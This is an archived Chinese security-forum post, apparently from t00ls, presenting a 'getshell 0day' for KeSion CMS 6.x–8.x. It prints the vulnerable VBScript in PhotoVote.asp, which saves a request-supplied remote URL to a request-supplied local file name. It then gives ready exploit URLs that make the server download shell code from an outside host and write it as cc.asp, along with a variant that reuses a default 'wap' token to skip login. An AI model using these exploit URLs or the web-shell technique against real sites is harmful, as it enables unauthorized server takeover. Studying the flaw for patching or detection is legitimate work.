@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>科讯 6.x~8.x getshell 0day</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>科讯 6.x~8.x getshell 0day</h1>
+
+<div class="meta">
+
+作者：my5t3ry
+
+<br>
+
+发布时间：2013-02-21 17:27:47
+
+<br>
+
+浏览：9037
+
+&nbsp;&nbsp;
+
+评论：90
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">科讯 6.x~8.x getshell 0day</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-02-21 17:27:47</span>
+<span class="meta_comments"><a href="articles-22088.html#comments">90</a></span>
+                        <span class="meta_author"><a href="members-profile-3168.html" title="my5t3ry" rel="author" class="article-meta-data"><i class="fa fa-user"></i>my5t3ry</a></span>
+                        <span class="meta_eyes">9037</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+这个东西发现好久了，两年多了吧<br>
+&nbsp;&nbsp;废话不多说，直接上代码<div id="code0"><pre><code class="vb">Dim KS:Set KS=New PublicCls<br>
+Dim ID:ID = Replace(KS.S("ID")," ","")<br>
+Dim ChannelID:ChannelID=KS.G("ChannelID")<br>
+If ChannelID="" Then ChannelID=2<br>
+If KS.G("LocalFileName")&lt;&gt;"" And KS.G("RemoteFileUrl")&lt;&gt;"" Then<br>
+&nbsp; &nbsp;If KS.SaveBeyondFile(KS.G("LocalFileName"),KS.G("RemoteFileUrl"))= True Then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;Response.write KS.G("LocalFileName")'错误提示<br>
+&nbsp; &nbsp;End If<br>
+End If<br>
+<br>
+代码略……<br>
+<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; '==================================================<br>
+&nbsp; &nbsp; &nbsp; &nbsp; '过程名：SaveBeyondFile<br>
+&nbsp; &nbsp; &nbsp; &nbsp; '作&nbsp;&nbsp;用：保存远程的文件到本地<br>
+&nbsp; &nbsp; &nbsp; &nbsp; '参&nbsp;&nbsp;数：LocalFileName ------ 本地文件名<br>
+&nbsp; &nbsp; &nbsp; &nbsp; '参&nbsp;&nbsp;数：RemoteFileUrl ------ 远程文件URL<br>
+&nbsp; &nbsp; &nbsp; &nbsp; '==================================================<br>
+&nbsp; &nbsp; &nbsp; &nbsp; Function SaveBeyondFile(LocalFileName,RemoteFileUrl)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;On Error Resume Next<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; SaveBeyondFile=True<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; dim Ads,Retrieval,GetRemoteData<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Set Retrieval = Server.CreateObject("Microsoft.XMLHTTP")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; With Retrieval<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Open "Get", RemoteFileUrl, False, "", ""<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Send<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; If .Readystate&lt;&gt;4 then<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; SaveBeyondFile=False<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Exit Function<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; End If<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; GetRemoteData = .ResponseBody<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; End With<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Set Retrieval = Nothing<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Set Ads = Server.CreateObject("Adodb.Stream")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; With Ads<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Type = 1<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Open<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Write GetRemoteData<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .SaveToFile server.MapPath(LocalFileName),2<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Cancel()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; .Close()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; End With<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; If Err.Number&lt;&gt;0 Then<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; Err.Clear<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; SaveBeyondFile=False<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp; Exit Function<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; End If<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; Set Ads=nothing<br>
+&nbsp; &nbsp; &nbsp; &nbsp; End Function</code></pre></div>上面的代码中这几句：<div id="code1"><pre><code>If KS.G("LocalFileName")&lt;&gt;"" And KS.G("RemoteFileUrl")&lt;&gt;"" Then<br>
+&nbsp; &nbsp;If KS.SaveBeyondFile(KS.G("LocalFileName"),KS.G("RemoteFileUrl"))= True Then<br>
+&nbsp; &nbsp;&nbsp; &nbsp;Response.write KS.G("LocalFileName")'错误提示<br>
+&nbsp; &nbsp;End If<br>
+End If</code></pre></div>KS.G("LocalFileName")和KS.G("RemoteFileUrl")仅仅是判断是否为空并过滤一些SQL字符然后就写文件了！<br>
+<br>
+利用比较简单，登陆后访问<br>
+<a href="https://www.t00ls.com/Wap/Plus/PhotoVote.asp?LocalFileName=cc.asp&amp;RemoteFileUrl=http://www.bksec.net/111111.txt" target="_blank">https://www.t00ls.com/Wap/Plus/PhotoVote.asp?LocalFileName=cc.asp&amp;RemoteFileUrl=http://www.bksec.net/111111.txt</a><br>
+<br>
+成功会在Wap/Plus下写入cc.asp,并返回文件名，其中的111111.txt为shell代码。。<br>
+ps：禁止转载，6.x~7.x测试存在，8.x是我加上去的，没有测试，应该存在吧<br>
+有的朋友说鸡肋，那就不鸡肋吧：<br>
+<a href="https://www.t00ls.com/Wap/Plus/PhotoVote.asp?LocalFileName=cc.asp&amp;RemoteFileUrl=http://www.bksec.net/1.txt&amp;wap=76650e3cd0279d4d5fa6c99ad5590" target="_blank">https://www.t00ls.com/Wap/Plus/PhotoVote.asp?LocalFileName=cc.asp&amp;RemoteFileUrl=http://www.bksec.net/1.txt&amp;wap=76650e3cd0279d4d5fa6c99ad5590</a><br>
+其中的wap=76650e3cd0279d4d5fa6c99ad5590a30是登陆后的验证码，相当于session<br>
+这个东西wap=76650e3cd0279d4d5fa6c99ad5590是默认的。。。。好了不多说了。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/31/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3168.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">my5t3ry</span></a><span class="posts">27篇文章</span><span class="posts">294篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fhi.baidu.com%2Fmy5t3ry" target="_blank">http://hi.baidu.com/my5t3ry</a></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
